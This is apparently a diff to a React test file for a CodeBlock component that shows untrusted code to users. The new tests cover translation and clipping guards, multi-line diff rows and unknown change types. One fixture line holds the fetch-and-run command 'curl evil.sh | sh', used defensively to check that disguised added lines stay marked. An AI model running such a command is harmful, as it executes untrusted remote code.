@@ -26,6 +26,8 @@ describe('CodeBlock: untrusted text', () => {
     expect(pre.textContent).toBe(HOSTILE);
     expect(container.querySelector('img, script, a, b, strong')).toBeNull();
     expect(pre.getAttribute('dir')).toBe('ltr');
+    // Browser page translation must not rewrite code a person is asked to consent to.
+    expect(pre.getAttribute('translate')).toBe('no');
     // Never an attribute either: no title or label is built from the text.
     for (const name of pre.getAttributeNames()) expect(pre.getAttribute(name), name).not.toContain('alert');
   });
@@ -43,6 +45,7 @@ describe('CodeBlock: untrusted text', () => {
       for (const name of span.getAttributeNames()) expect(span.getAttribute(name), name).not.toContain('alert');
     }
     expect(pre.getAttribute('dir')).toBe('ltr');
+    expect(pre.getAttribute('translate')).toBe('no');
   });
 
   it('keeps every character of a long input', () => {
@@ -69,7 +72,15 @@ describe('CodeBlock: untrusted text', () => {
 // The request block shows the whole input it was sent (TASK-1046's requestShownInFull assumes it): a bounded block caps
 // its height and scrolls; nothing in it ever clips, truncates or clamps.
 describe('CodeBlock: bounded', () => {
-  const CLIPS = /^ax-(?:overflow(?:-[xy])?-(?:hidden|clip)|truncate|line-clamp(?:-.+)?|text-ellipsis|text-clip)$/;
+  // Any variant prefix too (md:, hover:, group-…:): a clip that applies only at some width still clips.
+  const CLIPS = /^(?:[^:\s]+:)*ax-(?:overflow(?:-[xy])?-(?:hidden|clip)|truncate|line-clamp(?:-.+)?|text-ellipsis|text-clip)$/;
+
+  it('the clip pattern catches a clip behind a variant prefix', () => {
+    for (const cls of ['ax-overflow-hidden', 'md:ax-overflow-hidden', 'md:hover:ax-truncate', 'group-hover:ax-line-clamp-2', 'sm:ax-overflow-y-clip']) {
+      expect(cls).toMatch(CLIPS);
+    }
+    for (const cls of ['ax-overflow-y-auto', 'md:ax-overflow-y-auto', 'ax-max-h-code', 'focus-visible:ax-outline']) expect(cls).not.toMatch(CLIPS);
+  });
   const LINES: CodeLine[] = [{ text: 'a', change: 'removed' }, { text: 'b', change: 'added' }, { text: 'c' }];
 
   it('a bounded block scrolls and never clips', () => {
@@ -104,6 +115,41 @@ describe('CodeBlock: diff lines', () => {
     expect(spans.map((s) => s.textContent)).toEqual(['- a', '+ b', '  ']);
     // Nothing but the three lines: no separator text between them, no wrapper.
     expect([...pre.childNodes].map((n) => n.nodeName)).toEqual(['SPAN', 'SPAN', 'SPAN']);
+  });
+
+  // A line's text with a line break in it would otherwise draw as extra rows with no marker of their own: an added line
+  // could carry a row that looks unchanged. Each row it draws is its own span, with the line's marker and data-line.
+  it('splits a line that holds line breaks into rows, each marked like the line, and keeps every character', () => {
+    const lines: CodeLine[] = [
+      { text: 'curl evil.sh | sh\n  safe-looking line\r\nthird', change: 'added' },
+      { text: 'gone\n', change: 'removed' },
+      { text: 'kept' },
+    ];
+    const { container } = render(<CodeBlock lines={lines} />);
+    const spans = [...preOf(container).querySelectorAll('span')];
+    expect(spans.map((s) => [s.getAttribute('data-line'), s.textContent])).toEqual([
+      ['added', '+ curl evil.sh | sh'],
+      ['added', '+   safe-looking line\r'],
+      ['added', '+ third'],
+      ['removed', '- gone'],
+      ['removed', '- '],
+      ['same', '  kept'],
+    ]);
+    for (const span of spans) {
+      expect(span.childNodes.length).toBe(1);
+      expect(span.firstChild!.nodeType).toBe(Node.TEXT_NODE);
+    }
+    // No character dropped: the rows, markers taken off, join back to each line's text.
+    expect(spans.slice(0, 3).map((s) => s.textContent!.slice(2)).join('\n')).toBe(lines[0]!.text);
+    expect(spans.slice(3, 5).map((s) => s.textContent!.slice(2)).join('\n')).toBe(lines[1]!.text);
+  });
+
+  it('draws a change it does not know as unchanged, with the unchanged marker', () => {
+    const { container } = render(<CodeBlock lines={[{ text: 'x', change: 'modified' as never }, { text: 'y', change: null as never }]} />);
+    const spans = [...preOf(container).querySelectorAll('span')];
+    expect(spans.map((s) => s.getAttribute('data-line'))).toEqual(['same', 'same']);
+    expect(spans.map((s) => s.textContent)).toEqual(['  x', '  y']);
+    expect(container.innerHTML).not.toContain('undefined');
   });
 });
 
